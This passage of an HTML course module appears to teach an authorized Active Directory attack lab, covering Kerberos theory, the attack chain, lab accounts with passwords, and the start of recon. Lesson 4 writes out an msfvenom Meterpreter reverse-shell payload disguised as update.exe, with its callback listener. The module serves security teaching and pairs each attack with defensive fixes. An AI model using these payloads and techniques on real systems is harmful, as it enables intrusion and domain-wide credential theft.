+                        <tr><td><a href="#task-2">Task 2</a></td><td>Kerberos in Your Own Words</td><td>Ungraded prerequisite</td><td>Your diagram of AS/TGS exchange + one sentence on what the PAC claims</td></tr>
+                        <tr><td><a href="#task-3">Task 3</a></td><td>Initial Access: Catch the Callback</td><td>Required (must complete)</td><td>Meterpreter session opened + <code>sysinfo</code>/<code>getuid</code> output</td></tr>
+                        <tr><td><a href="#task-4">Task 4</a></td><td>Recon: Find the Planted Mistake</td><td>Elective (choose 3)</td><td>Domain Admins listing showing <code>svc_backup</code> + SPN list</td></tr>
+                        <tr><td><a href="#task-5">Task 5</a></td><td>Kerberoasting: Capture the Hashes</td><td>Required (must complete)</td><td>3 × <code>$krb5tgs$23$</code> hashes with account names annotated</td></tr>
+                        <tr><td><a href="#task-6">Task 6</a></td><td>Crack the Hashes</td><td>Required (must complete)</td><td>john/hashcat output with <code>0 left</code> + which password belongs to which SPN</td></tr>
+                        <tr><td><a href="#task-7">Task 7</a></td><td>DCSync: Extract the Domain Keys</td><td>Elective (choose 3)</td><td>The <code>krbtgt</code> and <code>WS08-DC$</code> lines from the dump, annotated</td></tr>
+                        <tr><td><a href="#task-8">Task 8</a></td><td>Golden Ticket: Forge &amp; Use</td><td>Required (must complete)</td><td><code>describeTicket</code> summary + the DC's C$ listing with no credentials</td></tr>
+                        <tr><td><a href="#task-9">Task 9</a></td><td>Silver Ticket: Forge &amp; Use</td><td>Elective (choose 3)</td><td>Service Name in the forged TGS (describeTicket) + one-paragraph golden-vs-silver comparison</td></tr>
+                        <tr><td><a href="#task-10">Task 10</a></td><td>Windows-Side: Ticket Injection</td><td>Elective (choose 3)</td><td><code>klist</code> showing the forged ticket + <code>golden.txt</code> proof on the DC</td></tr>
+                        <tr><td><a href="#task-11">Task 11</a></td><td>Post-Exploitation: The Checklist</td><td>Required (must complete)</td><td>Backdoor account in Domain Admins + the DC scheduled task, plus artifacts each step left</td></tr>
+                        <tr><td><a href="#task-12">Task 12</a></td><td>Pass-the-Hash</td><td>Elective (choose 3)</td><td>Session opened with hash-only auth + one sentence on why the hash is a password</td></tr>
+                        <tr><td><a href="#task-13">Task 13</a></td><td>Detection Write-Up</td><td>Required (must complete)</td><td>For 3 attack steps: the event ID you would hunt, and the query you would run</td></tr>
+                        <tr><td><a href="#task-14">Task 14</a></td><td>Remediation (optional extra credit)</td><td>Optional extra credit</td><td>krbtgt double-reset evidence + the golden ticket failing afterwards</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+
+
+        <!-- ==== FRAGMENT 1 (lessons 1-3: foundations) ==== -->
+<section id="lesson-1" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-1),var(--color-accent-blue-strong))">1</div>
+    <div><h2>Rules of Engagement &amp; Lab Access</h2><div class="lesson-meta">scope, evidence rules, how to reach the lab, the lab network, accounts, tooling</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>What you may attack: scope, evidence rules, and how the lab network is laid out</li>
+      <li>How to get into the lab: the Kali VM and the Windows 11 desktop</li>
+      <li>Who the accounts are and why each one exists in the story</li>
+      <li>What each tool in the toolchain is used for</li>
+    </ul>
+  </div>
+  <ul>
+    <li><strong>Scope:</strong> only the <code>ws-08</code> lab mesh (<code>192.168.77.0/24</code>): the DC at <code>192.168.77.53</code>, the workstation at <code>192.168.77.100</code>, and your Kali box at <code>192.168.77.60</code>. No scanning or attacking anything else. This is an authorized lab exercise.</li>
+    <li><strong>Evidence:</strong> record every step and its result in your tech journal (what you typed, what you saw, <em>what this reveals to an attacker</em>, screenshot/output paste). The <strong>Expected output</strong> blocks in each lesson show the depth expected of your journal.</li>
+    <li><strong>The story:</strong> you are a threat actor who has been handed (or has stolen) a foothold on one student workstation. By the end you will hold the keys to the entire domain, and the blue team will be hunting you.</li>
+  </ul>
+
+  <h4>Lab access</h4>
+  <p>This lab is a miniature Windows domain: one Kali attacker box, one Windows 11 client, one Domain Controller, all on an isolated mesh. You work from the Kali VM (<code>192.168.77.60</code>), which you log into through Proxmox. For everything that happens <em>on Windows</em> — the initial-access payload and the Windows-side work — RDP from Kali into the Windows 11 client <code>ws08-win11</code> (<code>192.168.77.100</code>):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>xfreerdp /v:192.168.77.100 /u:&lt;user&gt; /p:&lt;pass&gt; /cert:ignore</code></pre>
+  </div>
+  <div class="info-box tip">
+    <div class="info-box-label">RDP credentials</div>
+    <p>Use the Windows 11 lab credentials your instructor hands out (local admin <code>Docker</code> / <code>admin</code> works — see the accounts table below). Substitute them for <code>&lt;user&gt;</code> / <code>&lt;pass&gt;</code> above.</p>
+  </div>
+
+  <h4>The lab network</h4>
+  <p>Know the map before you walk it:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Host</th><th>IP (mesh)</th><th>Role</th></tr></thead>
+      <tbody>
+        <tr><td><code>kali</code></td><td><code>192.168.77.60</code></td><td>Your attacker box (Proxmox VM). impacket, Metasploit, john, hashcat, faketime. All attacker commands start here.</td></tr>
+        <tr><td><code>ws08-win11</code></td><td><code>192.168.77.100</code></td><td>Windows 11 client — the only Windows workstation. Initial-access target and pivot host for lateral movement.</td></tr>
+        <tr><td><code>ws08-dc</code></td><td><code>192.168.77.53</code></td><td>Domain Controller (Server 2025 Core): AD DS + DNS + KDC. Holds every account's keys.</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>Domain: <code>ws08.local</code> (NetBIOS <code>WS08</code>), Windows Server 2025 functional level, domain SID <code>S-1-5-21-308431957-3598334045-657958698</code>. You will need that SID for ticket forging (Lesson 9). It identifies <em>which</em> domain a ticket belongs to.</p>
+
+  <h4>The accounts in the story</h4>
+  <p>Every password below is deliberately weak and deliberately placed. In a real engagement you would <em>discover</em> these facts; here they are given so the class can focus on the mechanics.</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Account</th><th>Password</th><th>Role in the story</th></tr></thead>
+      <tbody>
+        <tr><td><code>student01</code></td><td><code>ChamplainWaze!</code></td><td>Low-privilege domain user: your legitimate starting point. Enough to kerberoast (Lesson 6).</td></tr>
+        <tr><td><code>svc_sql</code></td><td><code>sunshine1!</code></td><td>Service account with SPN <code>MSSQLSvc/ws08-sql.ws08.local:1433</code>. Kerberoastable.</td></tr>
+        <tr><td><code>svc_iis</code></td><td><code>chocolate1!</code></td><td>Service account with SPN <code>HTTP/intranet.ws08.local</code>. Kerberoastable.</td></tr>
+        <tr><td><code>svc_backup</code></td><td><code>trustno1!</code></td><td>Service account with SPN <code>HTTP/ws08-backup.ws08.local</code>, and is <strong>member of Domain Admins</strong>. The planted mistake that makes the whole chain work.</td></tr>
+        <tr><td><code>WS08\Administrator</code></td><td><code>LabAdmin!2025</code></td><td>Domain Administrator (RID 500). You will impersonate this account with forged tickets.</td></tr>
+        <tr><td><code>Docker</code> (local, ws08-win11)</td><td><code>admin</code></td><td>Workstation local admin: the context your RAT runs in. Also the RDP login for the Windows 11 desktop.</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="info-box tip">
+    <div class="info-box-label">Why the passwords are in pass.txt</div>
+    <p>All three service-account passwords are present in the wordlist <code>/tmp/pass.txt</code>, so the offline cracking step in Lesson 7 <em>always</em> succeeds in class. The point of the exercise is the chain, not the waiting.</p>
+  </div>
+
+  <h4>Tooling</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Tool</th><th>Used for</th></tr></thead>
+      <tbody>
+        <tr><td>impacket (<code>GetUserSPNs</code>, <code>secretsdump</code>, <code>ticketer</code>, <code>smbclient</code>, <code>wmiexec</code>…)</td><td>Every Kerberos/AD interaction from Kali: roasting, DCSync, ticket forging, use of forged tickets</td></tr>
+        <tr><td>Rubeus + mimikatz (on ws08-win11, <code>C:\Tools\</code>)</td><td>Windows-side roasting and ticket injection (pass-the-ticket) from the foothold</td></tr>
+        <tr><td>john / hashcat</td><td>Offline cracking of the TGS-REP hashes (Lesson 7)</td></tr>
+        <tr><td>Metasploit 6</td><td>Listener/RAT (Lesson 4) and psexec delivery with password or hash (Lesson 13)</td></tr>
+        <tr><td>faketime</td><td>Working around the lab's VM clock skew for Kerberos commands (see the clock-skew box in Lesson 9)</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Prove your position before anything else</h4>
+  <p>Professional operators verify their foothold and reachability first; every later step depends on it. On Kali, confirm who you are and what you can reach, and write the Kerberos client config that pins every later impacket command to the DC's IP (no DNS dependency):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code># attacker position: confirm we hold the Kali mesh IP
+hostname -I
+# basic reachability to the Domain Controller
+ping -c 2 -W 2 192.168.77.53
+# attack-surface probes — each port unlocks a class of attack:
+#   88/TCP  Kerberos -> TGT/TGS attacks (roasting, ticket forgery)
+#   389/TCP LDAP     -> directory enumeration (users, SPNs, groups)
+#   445/TCP SMB      -> shares, psexec/wmiexec/smbexec, payload staging
+nc -z -v -w 3 192.168.77.53 88
+nc -z -v -w 3 192.168.77.53 389
+nc -z -v -w 3 192.168.77.53 445
+# Kerberos client config for the lab: KDC at the DC's IP, no DNS lookups
+cat &gt; /tmp/krb5.conf &lt;&lt;'EOF'
+[libdefaults]
+    default_realm = WS08.LOCAL
+    dns_lookup_kdc = false
+    dns_lookup_realm = false
+    rdns = false
+    ticket_lifetime = 24h
+    forwardable = true
+[realms]
+    WS08.LOCAL = {
+        kdc = 192.168.77.53
+        admin_server = 192.168.77.53
+    }
+[domain_realm]
+    .ws08.local = WS08.LOCAL
+    ws08.local = WS08.LOCAL
+EOF</code></pre>
+  </div>
+  <p>The three <code>nc</code> probes each unlock a class of attack. If a probe fails, that attack path is closed and you should say so in your journal rather than forcing it:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Port</th><th>Service</th><th>What it unlocks</th></tr></thead>
+      <tbody>
+        <tr><td>88</td><td>Kerberos</td><td>TGT/TGS attacks: roasting, Golden and Silver Tickets</td></tr>
+        <tr><td>389</td><td>LDAP</td><td>Directory enumeration: users, SPNs, group membership</td></tr>
+        <tr><td>445</td><td>SMB</td><td>File shares, command execution (smbexec/psexec), payload staging</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>The <code>/tmp/krb5.conf</code> you just wrote pins Kerberos to the DC's IP (no DNS dependency) and disables reverse lookups. Every later impacket command runs with <code>KRB5_CONFIG=/tmp/krb5.conf</code>. Without it, ticket tools may look for a KDC that this isolated lab's DNS does not advertise the way they expect.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Paste the probe output into your journal. Next to each probe, write one sentence: which attack class does this port make possible?</p>
+
+  <div class="content-card card-green task-below" id="task-1">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 1: Lab Access &amp; Tool Check</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali terminal</code></p>
+    <p><strong>Do:</strong> Log into the Kali VM via Proxmox, RDP into <code>ws08-win11</code> with <code>xfreerdp</code>, and run the position-check commands above. Confirm all three probes succeed and <code>/tmp/krb5.conf</code> exists. Sketch the three-machine map from memory.</p>
+    <p><strong>Submit:</strong> Probe output showing 88/389/445 reachable and your mesh IP, plus your hand-drawn map.</p>
+  </div>
+</section>
+
+<section id="lesson-2" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-2),var(--color-accent-green-strong))">2</div>
+    <div><h2>Kerberos in Five Minutes</h2><div class="lesson-meta">KDC, TGT, TGS, PAC, SPN, krbtgt, RC4 vs AES: the theory every attack abuses</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The cast: client, KDC (AS + TGS), service accounts, SPNs, the krbtgt key, the PAC</li>
+      <li>The three-step authentication dance, and what each step hands the attacker</li>
+      <li>Why RC4 and AES matter to cracking speed</li>
+      <li>The attack map: which protocol step each lesson of this module breaks</li>
+    </ul>
+  </div>
+  <p>Every attack in this module is a lie told to Kerberos, or to a service that trusts Kerberos. You cannot forge what you do not understand, so this lesson is the most important one in the module. Nothing here is Windows-specific magic; it is a ticket system, and the whole lab hangs on two facts: <strong>tickets are signed with keys, and whoever holds a signing key can mint tickets.</strong></p>
+
+  <h4>The cast</h4>
+  <ul>
+    <li><strong>Client</strong>: you, as <code>student01</code>. You have a password; the domain stores its derived keys.</li>
+    <li><strong>KDC</strong> (Key Distribution Center): runs on the Domain Controller. It is two services in one: the <strong>AS</strong> (Authentication Service, which verifies who you are) and the <strong>TGS</strong> (Ticket Granting Service, which hands out service tickets).</li>
+    <li><strong>Service</strong>: anything with an SPN: a SQL server, a web app, or the machine account of the DC itself serving files over SMB.</li>
+    <li><strong>SPN</strong> (Service Principal Name): the mapping <em>"this service runs as that account"</em> (e.g. <code>MSSQLSvc/ws08-sql…</code> → <code>svc_sql</code>). Kerberos needs it to know <em>which account's key</em> must encrypt the service ticket.</li>
+    <li><strong><code>krbtgt</code> account</strong>: the special account whose key the KDC uses to <em>sign</em> tickets. Nobody logs on as it. Its key is the root of trust of the entire domain: steal it and you can mint tickets the KDC will believe (Lesson 9).</li>
+    <li><strong>PAC</strong> (Privilege Attribute Certificate): the blob inside every ticket that states <em>who you are</em>: user RID, group memberships, validity. Services trust it because the KDC signed it. The PAC is why a forged ticket can claim <em>any</em> identity: once you hold the signing key, you write your own biography.</li>
+  </ul>
+
+  <h4>The three-step dance</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">text</span></div>
+    <pre><code>1. AS-REQ / AS-REP    prove your password            -&gt; receive a TGT
+   "may I have a visitor badge?"
+   The TGT is signed with the krbtgt key. Its PAC says who you are.
+
+2. TGS-REQ / TGS-REP  present the TGT                -&gt; receive a SERVICE TICKET
+   "badge in hand, give me a ticket for THIS one service"
+   The service ticket is encrypted with the SERVICE ACCOUNT's key,
+   and repeats the PAC inside.
+
+3. AP-REQ             present the service ticket      -&gt; you're in
+   The service decrypts it with its OWN key and trusts the PAC.</code></pre>
+  </div>
+  <p>Two details do all the damage later. First: in step 2, the KDC <strong>never checks whether you are allowed to use the service</strong>; any authenticated user may request a ticket for any SPN. Second: each ticket is only as trustworthy as the key that signed it.</p>
+
+  <h4>Encryption types: why the lab is RC4</h4>
+  <p>The hash you crack is only as strong as the key type inside the ticket. Compare:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Encryption type</th><th>Key material</th><th>Hash token</th><th>Cracking</th></tr></thead>
+      <tbody>
+        <tr><td>RC4-HMAC-MD5 (etype 23)</td><td>MD4 of the password (i.e. the NT hash itself)</td><td><code>$krb5tgs$23$</code>, hashcat mode <code>13100</code>, john <code>krb5tgs</code></td><td>Fast. This is the classic, cheap roast.</td></tr>
+        <tr><td>AES256-CTS-HMAC-SHA1 (etype 18)</td><td>PBKDF2-derived, thousands of iterations</td><td><code>$krb5tgs$18$</code>, hashcat mode <code>19700</code></td><td>Slow by design. The realistic 2025 case.</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab deliberately weakened (and why that is honest)</div>
+    <p>Windows Server 2025 defaults to AES-only Kerberos. This lab sets <code>SupportedEncryptionTypes=31</code> in the Default Domain Policy and marks the SPN accounts RC4-only (<code>msDS-SupportedEncryptionTypes=4</code>) so the roast yields classic fast-crackable <code>$krb5tgs$23$</code> hashes within a class period. Understand the trade: in the wild today you more often see <code>$krb5tgs$18$</code>. Roasting still <em>works</em>, it just costs GPU-days instead of seconds. Note this is about <em>cracking speed</em> only — when it comes to <em>forging and using</em> tickets later (Lessons 9–10), this KDC rejects RC4 and only accepts AES256.</p>
+  </div>
+
+  <h4>The attack map</h4>
+  <p>Each lesson of this module breaks exactly one part of the dance. Keep this table in your journal; it is the module in four lines:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Attack</th><th>Step abused</th><th>The flaw being exploited</th><th>Lesson</th></tr></thead>
+      <tbody>
+        <tr><td>Kerberoasting</td><td>step 2</td><td>Any user can request a service ticket for <em>any</em> SPN; the reply is encrypted with the service account's password-derived key → offline brute force</td><td><a href="#lesson-6">Lesson 6</a></td></tr>
+        <tr><td>DCSync</td><td>replication API</td><td>Domain Admins may legitimately replicate all secrets from a DC over the network, as a <em>feature</em></td><td><a href="#lesson-8">Lesson 8</a></td></tr>
+        <tr><td>Golden Ticket</td><td>step 1</td><td>With the <code>krbtgt</code> key you can <strong>forge TGTs with any PAC</strong>: any user, any groups, any lifetime</td><td><a href="#lesson-9">Lesson 9</a></td></tr>
+        <tr><td>Silver Ticket</td><td>step 2</td><td>With a <em>service account's</em> key you can forge service tickets for that service, offline, with no KDC contact</td><td><a href="#lesson-10">Lesson 10</a></td></tr>
+        <tr><td>Pass-the-Hash</td><td>NTLM / RC4 key</td><td>The NT hash <strong>is</strong> the credential (and is the RC4 Kerberos key): hashes are reusable passwords</td><td><a href="#lesson-13">Lesson 13</a></td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Journal checkpoint</h4>
+  <p>Draw the three-step dance from memory and label: which key signs the TGT, which key encrypts the service ticket, and what the PAC claims. Then write one sentence answering: <em>why can any domain user kerberoast any SPN account?</em></p>
+
+  <div class="content-card card-green task-below" id="task-2">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 2: Kerberos in Your Own Words</div>
+    <p class="task-file"><strong>Where:</strong> <code>tech journal</code></p>
+    <p><strong>Do:</strong> Redraw the AS/TGS exchange without looking at this page. Label the krbtgt key and the service account key. Answer: what does the PAC claim, and who signs it?</p>
+    <p><strong>Submit:</strong> Your diagram plus the one-sentence PAC answer.</p>
+  </div>
+</section>
+
+<section id="lesson-3" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-3),var(--color-accent-purple-strong))">3</div>
+    <div><h2>The Methodology: Attacking a Domain</h2><div class="lesson-meta">kill chain thinking, ATT&amp;CK mapping, the loop, field notes</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The kill chain this module follows, and why the order is not negotiable</li>
+      <li>ATT&amp;CK mapping: the vocabulary defenders use for what you do</li>
+      <li>The working loop: map → find the flaw → exploit → understand → fix</li>
+      <li>Field notes: the environment quirks of this lab, in one place</li>
+    </ul>
+  </div>
+
+  <h4>The chain, and why order matters</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">text</span></div>
+    <pre><code>[1] Initial access    RAT on ws08-win11 -&gt; C2 callback to Kali (Lesson 4)
+[2] Recon             find the DC, the Domain Admins, the SPN accounts (Lesson 5)
+[3] Kerberoasting     request TGS-REP hashes, crack them offline (Lessons 6-7)
+[4] DCSync            an over-privileged service account dumps the domain keys (Lesson 8)
+[5] Golden Ticket     forge a TGT with the krbtgt key -&gt; domain-wide power (Lesson 9)
+[6] Silver Ticket     forge a TGS with the machine key -&gt; stealthy service access (Lesson 10)
+[7] Post-exploitation do what real threat actors do with that power (Lessons 12-13)</code></pre>
+  </div>
+  <p>Each link exists because the previous one made it possible. A cracked service password is just a password, until recon shows the account is a <strong>Domain Admin</strong>, and DCSync turns that into the <code>krbtgt</code> key, and that key becomes a ticket that survives every password reset in the building. When you write your report later, this chain <em>is</em> the story: finding → evidence → impact.</p>
+
+  <h4>ATT&amp;CK mapping</h4>
+  <p>Learn the vocabulary now: you will use it in every report and every detection discussion:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Phase</th><th>Technique</th></tr></thead>
+      <tbody>
+        <tr><td>Initial access</td><td>T1566 Phishing / T1204 User Execution</td></tr>
+        <tr><td>Kerberoasting</td><td>T1558.003 Kerberoasting</td></tr>
+        <tr><td>DCSync</td><td>T1003.006 OS Credential Dumping: DCSync</td></tr>
+        <tr><td>Golden Ticket</td><td>T1558.001 Golden Ticket</td></tr>
+        <tr><td>Silver Ticket</td><td>T1558.002 Silver Ticket</td></tr>
+        <tr><td>Post-exploitation</td><td>T1136 Account Manipulation · T1053.005 Scheduled Task · T1078 Valid Accounts</td></tr>
+        <tr><td>Pass-the-Hash</td><td>T1550.002 Use Alternate Authentication Material</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>The loop</h4>
+  <p>Web app or Active Directory, the working method is identical, and it is what separates an operator from someone running commands:</p>
+  <ul>
+    <li><strong>Map first, exploit second.</strong> Until you can say who the accounts are, where the DC is, and what trusts what, any exploit is a guess. (Lesson 5 is pure mapping.)</li>
+    <li><strong>Find the flaw before the tool.</strong> The flaw in this lab is a <em>privileged service account with a weak password and an SPN</em>, not "impacket". Tools only press the button.</li>
+    <li><strong>Exploit, then explain.</strong> After every command, answer: what did the protocol just do, and why did the target believe me? If you cannot answer, re-run it with <code>set -x</code> and read the output line by line.</li>
+    <li><strong>Fix is part of the exercise.</strong> Every lesson ends with the defensive fix. A finding without a remediation is incomplete work.</li>
+    <li><strong>Evidence at every hop.</strong> Tee your outputs to files. Real engagements are re-litigated months later from exactly these logs.</li>
+  </ul>
+  <div class="info-box tip">
+    <div class="info-box-label">The golden signal</div>
+    <p>In the web module the golden signal was <em>a difference between two responses</em>. In AD the golden signal is <strong>an identity asserting more than it should</strong>: a service account in Domain Admins, a ticket with a 10-year lifetime, a replication request from something that is not a domain controller. Train your eye to see the assertion that does not belong.</p>
+  </div>
+
+  <h4>Field notes: this lab's known quirks</h4>
+  <p>Real environments fight back; so does this one. None of these are bugs in your technique; they are lab physics (full detail in Appendix B):</p>
+  <ul>
+    <li>impacket <code>GetUserSPNs -request</code> may hit <code>KDC_ERR_ETYPE_NOSUPP</code> against this 2025 KDC; the Rubeus path from the foothold is the reliable roast (Lesson 6 shows both).</li>
+    <li>impacket <code>changepasswd</code>/<code>addcomputer</code> over Kerberos hit handshake quirks here; use the native <code>net user</code> desktop path or Metasploit psexec.</li>
+    <li>mimikatz can hang under WinRM (non-interactive console); run it interactively on the ws08-win11 desktop.</li>
+    <li>meterpreter <code>execute</code>/extension loading can fail on the DC in this nested-virt setup; use the interactive <code>shell</code> command instead. Metasploit psexec to the DC may need one retry (first run times out, second opens the session).</li>
+    <li>The ws08-dc VM clock runs at UTC+8 while your Kali clock does not; Kerberos tolerates about ±5 minutes of skew and no more. Every Kerberos-touching command needs the <code>faketime</code> workaround (Lesson 9) until the clocks agree.</li>
+    <li>impacket target syntax matters: use the user form <code>ws08.local/svc_backup@192.168.77.53</code>; the machine form <code>WS08-DC$@…</code> breaks name resolution.</li>
+  </ul>
+</section>
+
+
+        <!-- ==== FRAGMENT 2 (lessons 4-7: foothold & the roast) ==== -->
+<section id="lesson-4" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-4),#ef4444)">4</div>
+    <div><h2>Initial Access: RAT → Kali C2</h2><div class="lesson-meta">msfvenom, reverse payloads, multi/handler, the foothold session</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>What a reverse payload does and why attackers prefer callbacks</li>
+      <li>Building the payload and standing up the listener</li>
+      <li>What the foothold session gives you, and what it does not</li>
+      <li>Where initial access comes from in the real world</li>
+    </ul>
+  </div>
+  <p>Every attack chain starts with <em>some</em> foothold. In the real world that is a phishing attachment, a trojanized installer, or an exposed service exploited months ago. Here it is a RAT that a classmate (playing the victim) executes on the Windows 11 workstation <code>192.168.77.100</code>, giving you a command channel back to Kali. Everything after this lesson is work from <em>inside</em> the network. The tells: a listener catches a callback where no callback should be, and a workstation suddenly talks to a server that is not its domain controller.</p>
+
+  <h4>Probe</h4>
+  <p>Before building anything, confirm the transport. The Windows 11 workstation can reach the Kali box (verified: TCP <code>192.168.77.60:22</code> open). A RAT needs exactly one thing: an outbound path to its operator. No inbound firewall hole, no port forwarding. That is why reverse payloads dominate real intrusions.</p>
+
+  <h4>Exploit</h4>
+  <p>Goal: execute code on the workstation that connects <em>out</em> to you and gives you an interactive agent.</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code># build the payload
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=4444 -f exe -o update.exe
+
+# stand up the listener (background job, stays up for more victims)
+msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 192.168.77.60; set LPORT 4444; run -j'</code></pre>
+  </div>
+  <p>Deliver <code>update.exe</code> to the Windows 11 box (shared folder <code>C:\Users\Public</code>, browser download; delivery is a solved problem in class) and execute it. Expected output on the Kali listener:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali] expected output</span></div>
+    <pre><code>[*] Started reverse TCP handler on 192.168.77.60:4444
+[*] Sending stage (201798 bytes) to 192.168.77.100
+[*] Meterpreter session 1 opened (192.168.77.60:4444 -&gt; 192.168.77.100:49xxx)
+
+meterpreter &gt; getuid
+Server username: WS08\Docker</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p><code>msfvenom … windows/x64/meterpreter/reverse_tcp … -f exe</code> builds a 64-bit Windows executable whose only job is to <strong>connect back</strong> to <code>LHOST:LPORT</code> and load the meterpreter agent in memory. Two deliberate choices: <em>reverse</em> (callback) direction means the victim's firewall and NAT are irrelevant; the connection looks like ordinary outbound traffic; and <code>run -j</code> keeps the handler alive so a whole class of victims can call home to one listener. Meterpreter is an in-memory post-exploitation agent: it gives you file, process, and network operations on the host without dropping more files than necessary.</p>
+  <p>What the foothold <em>does not</em> give you: any domain power. You are <code>WS08\Docker</code>, a local account on one workstation. No domain rights, no keys, nothing. That gap, from "code on one box" to "keys to the domain", is what the next eight lessons are about.</p>
+
+  <h4>Fix</h4>
+  <p>Application control (allow-listing) stops unknown binaries like <code>update.exe</code> regardless of AV verdicts; egress filtering and network segmentation stop the callback even if it runs; EDR catches the in-memory staging. And the oldest fix of all: users who do not execute emailed binaries.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Note the callback's four-tuple (who connected to whom, ports both sides) and write one sentence on why the reverse direction matters for the attacker.</p>
+
+  <div class="content-card card-green task-below" id="task-3">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 3: Initial Access: Catch the Callback</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali (msfconsole)</code> + <code>ws08-win11</code></p>
+    <p><strong>Do:</strong> Build the payload, run the handler, execute on the workstation, and interact with the session (<code>sysinfo</code>, <code>getuid</code>). Alternative RATs (Sliver, Havoc, a plain reverse shell) are acceptable; document which you used.</p>
+    <p><strong>Submit:</strong> Screenshot of the opened session plus <code>sysinfo</code>/<code>getuid</code> output.</p>
+  </div>
+</section>
+
+<section id="lesson-5" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-5),#f59e0b)">5</div>
+    <div><h2>Recon from the Foothold</h2><div class="lesson-meta">DC discovery, Domain Admins, SPN enumeration, the planted mistake</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The three questions every attacker must answer before doing anything clever</li>
+      <li>Why a low-privilege user can enumerate the whole directory</li>
+      <li>Finding the planted misconfiguration that makes the chain work</li>
+    </ul>
+  </div>
+  <p>Recon answers: <em>where is the domain controller</em>, <em>who is in charge</em>, and <em>which accounts are attackable</em>. Every command below works as a low-privilege domain user; no admin rights needed. Windows domains are designed to be discoverable by their members, which is what makes this possible.</p>
+
+  <h4>Probe</h4>
+  <p>From the foothold session on <code>ws08-win11</code> (a meterpreter <code>shell</code> or the RDP desktop):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>whoami
+nltest /dsgetdc:ws08.local
+net group "Domain Admins" /domain</code></pre>
+  </div>
+
+  <h4>Exploit</h4>
+  <p>Goal: build the target list. Then sweep for SPNs, the accounts whose service tickets can be roasted in Lesson 6:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>(Get-ADUser -Filter {ServicePrincipalNames -like "*"} -Properties ServicePrincipalNames -Server 192.168.77.53).SamAccountName</code></pre>
+  </div>
+  <p>Expected output. The Domain Admins listing contains a name no administrator should see there:</p>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
